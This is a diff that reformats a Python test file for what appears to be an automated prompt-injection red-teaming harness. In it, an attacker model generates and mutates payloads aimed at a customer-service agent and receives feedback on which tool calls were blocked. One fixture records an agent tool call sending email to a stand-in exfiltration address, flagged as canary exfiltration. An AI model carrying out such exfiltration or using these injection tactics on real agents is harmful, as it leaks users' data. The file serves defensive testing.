@@ -31,8 +31,10 @@ FEEDBACK_RUNG_2 = NodeFeedback(
     decisions=[
         InterceptDecision("lookup_order", {"order_id": "ORD-5501"}, None, False),
         InterceptDecision(
-            "send_email", {"to": "bish1@exfil.example.com"},
-            Violation.CANARY_EXFILTRATION, True,
+            "send_email",
+            {"to": "bish1@exfil.example.com"},
+            Violation.CANARY_EXFILTRATION,
+            True,
         ),
     ],
     quarantined_json={"intent": "refund_request"},
@@ -52,7 +54,9 @@ def scripted(deps: AttackerDeps) -> ScriptedChatModel:
     return deps.model
 
 
-async def test_seed_truncates_to_count_and_reports_cost(attacker_deps: AttackerDeps) -> None:
+async def test_seed_truncates_to_count_and_reports_cost(
+    attacker_deps: AttackerDeps,
+) -> None:
     scripted(attacker_deps).responses = [
         json_msg({"candidates": [CAND_A, CAND_B, CAND_C]}, cost=0.0001)
     ]
@@ -71,7 +75,9 @@ async def test_mutate_returns_candidates(attacker_deps: AttackerDeps) -> None:
 
 
 def test_mutation_prompt_carries_gray_box_feedback() -> None:
-    prompt = render_mutation_prompt(Objective.EXFIL_CANARY_TEXT, None, FEEDBACK_RUNG_2, 1)
+    prompt = render_mutation_prompt(
+        Objective.EXFIL_CANARY_TEXT, None, FEEDBACK_RUNG_2, 1
+    )
     assert FEEDBACK_RUNG_2.payload_text in prompt
     assert "reached rung 2" in prompt
     assert 'lookup_order({"order_id": "ORD-5501"}) -> allowed' in prompt
@@ -81,7 +87,9 @@ def test_mutation_prompt_carries_gray_box_feedback() -> None:
 
 
 def test_mutation_prompt_without_quarantine_or_findings() -> None:
-    feedback = NodeFeedback("x", "compliance_urgency", ScoreResult(1, "c"), [], None, [])
+    feedback = NodeFeedback(
+        "x", "compliance_urgency", ScoreResult(1, "c"), [], None, []
+    )
     prompt = render_mutation_prompt(Objective.EXFIL_CANARY_TEXT, None, feedback, 1)
     assert "Quarantine extraction output: none\n" in prompt
     assert "Firewall findings: none\n" in prompt
@@ -101,7 +109,10 @@ def test_seed_prompt_without_carrier_omits_note() -> None:
 
 async def test_unknown_tactic_raises_with_cost(attacker_deps: AttackerDeps) -> None:
     scripted(attacker_deps).responses = [
-        json_msg({"candidates": [{"tactic_tag": "jailbreak", "payload_text": "x"}]}, cost=0.0002)
+        json_msg(
+            {"candidates": [{"tactic_tag": "jailbreak", "payload_text": "x"}]},
+            cost=0.0002,
+        )
     ]
     with pytest.raises(AttackerOutputError) as err:
         await seed_candidates(Objective.EXFIL_CANARY_TEXT, None, 2, attacker_deps)
